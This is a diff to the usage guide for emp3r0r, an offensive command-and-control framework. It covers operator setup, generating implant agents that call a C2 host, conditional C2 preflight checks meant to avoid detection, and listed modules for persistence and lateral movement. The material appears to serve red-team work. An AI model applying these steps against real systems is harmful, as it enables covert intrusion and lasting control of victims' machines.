@@ -14,30 +14,36 @@ emp3r0r server --c2-hosts 'your.domain.com' --port 12345 --operators 2
 Then, connect as an operator:
 
 ```bash
-emp3r0r client --c2-port 12345 --server-wg-key 'key...' --c2-host your.domain.com
+emp3r0r client --c2-port 12345 \
+    --server-wg-key 'server_wg_pubkey...' \
+    --server-wg-ip '10.10.0.1' \
+    --operator-wg-ip '10.10.0.2' \
+    --operator-wg-key 'operator_wg_private_key...' \
+    --c2-host <C2_PUBLIC_IP>
 ```
 
 > [!NOTE]
 > Before moving to agent generation, consider customizing your transport paths in the `Customizable Transport` section of the console or during `generate`.
 
-## 2. Generate an Agent (with Conditional C2)
+## 2. Generate an Agent
 
-Generate the agent from the console and enable conditional C2 so it only calls home when your indicator is online. Use a non-zero `--indicator-wait-max` or the feature stays off.
+Generate the agent from the console with explicit payload and transport flags.
 
 ```bash
-# In the emp3r0r console (validate flags in generate cmd)
-generate --type linux_executable --arch amd64 \
-    --indicator https://example.com/ok.txt \
-    --indicator-wait-min 60 --indicator-wait-max 180
+# In the emp3r0r console
+generate --type linux_executable --arch amd64 --cc your.domain.com
 ```
 
 Key flags (see `generate -h`):
 
 - `--type`: Payload type (`linux_executable`, `linux_so`, `windows_executable`, `windows_dll`).
 - `--arch`: Target architecture (`amd64`, `386`, `arm64`, ...).
-- `--indicator`: URL agents must reach before contacting C2.
-- `--indicator-wait-min` / `--indicator-wait-max`: Randomized delay between indicator checks. **`--indicator-wait-max` must be > 0** to enable conditional C2.
-- `--cc`, `--proxy`, `--cdn`, `--kcp`: Transport options as needed.
+- `--cc`: C2 address (required).
+- `--p2p`, `--direct-c2`, `--peers`: Mesh modes (Gateway/Silent Node).
+- `--p2p-transport`: Mesh hop transport (`mtls` default, or `kcp`).
+- `--proxy`, `--cdn`, `--kcp`: C2 transport options as needed.
+
+Conditional C2 is controlled by `emp3r0r.json` (`PreflightURL`, `PreflightIntervalMin`, `PreflightIntervalMax`).
 
 The generated agent is saved under `~/.emp3r0r` (default workspace).
 
@@ -138,7 +144,7 @@ For Linux targets, the **`shellcode_stager`** via memory execution is the gold s
 
 ## 5. Execution and Connectivity
 
-The agent will now check your **Conditional C2 indicator** (if configured). It will not contact the C2 server until the indicator is live and the randomized wait window has passed.
+If Conditional C2 is enabled in config, the agent performs preflight checks before opening full C2 channels.
 
 Once connected, you'll see a notification in the `emp3r0r` console.
 
@@ -203,8 +209,8 @@ run
 ```
 
 - **In-Memory Helpers**:
-    - Use `sysinfo` for a rapid system overview.
-    - Use the `mem://` prefix for memory-backed, encrypted file operations (e.g., `put local_file mem://secret`).
+  - Use `sysinfo` for a rapid system overview.
+  - Use the `mem://` prefix for memory-backed, encrypted file operations (e.g., `put local_file mem://secret`).
 - **Lateral Movement**: Use the `listener` module to serve stagers/payloads internally.
 - **Persistence**: Use the `get_persistence` module.
 - **BOF Modules**: Stealthily execute small, specialized tasks using **Linux/Windows BOFs**.
